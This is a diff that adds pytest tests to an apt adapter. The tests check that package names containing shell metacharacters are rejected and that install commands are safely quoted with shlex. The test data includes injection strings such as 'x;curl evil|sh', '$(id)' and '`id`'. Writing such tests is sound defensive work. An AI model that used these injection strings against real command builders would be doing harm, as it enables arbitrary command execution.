@@ -78,6 +78,24 @@ def test_winget_maps_toolchains_msvc_and_rustup_and_reports_unknown():
     assert found["report-only"].packages == ["libfoo"]
 
 
+def test_apt_refuses_unsafe_names_and_quotes_the_command():
+    names = ["libssl-dev", "x;curl evil|sh", "$(id)", "`id`", "lib foo", "libfoo=1.2-3"]
+    found = by_manager(apt.propose([Requirement(tool=n, source=Source.PROSE) for n in names]))
+    assert found["apt"].packages == ["libssl-dev", "libfoo=1.2-3"]
+    assert found["apt"].commands[0].command == "apt-get install -y --no-install-recommends libssl-dev libfoo=1.2-3"
+    assert found["report-only"].packages == ["x;curl evil|sh", "$(id)", "`id`", "lib foo"]
+    assert found["report-only"].commands == []
+
+
+def test_apt_command_is_built_with_shlex_join():
+    import shlex
+
+    [p] = apt.propose(reqs("cmake", "g++", "libc6:i386"))
+    assert shlex.split(p.commands[0].command) == [
+        "apt-get", "install", "-y", "--no-install-recommends", "cmake", "g++", "libc6:i386",
+    ]
+
+
 @pytest.mark.parametrize("adapter", [apt, brew, winget])
 def test_empty_requirements_give_no_proposals(adapter):
     assert adapter.propose([]) == []
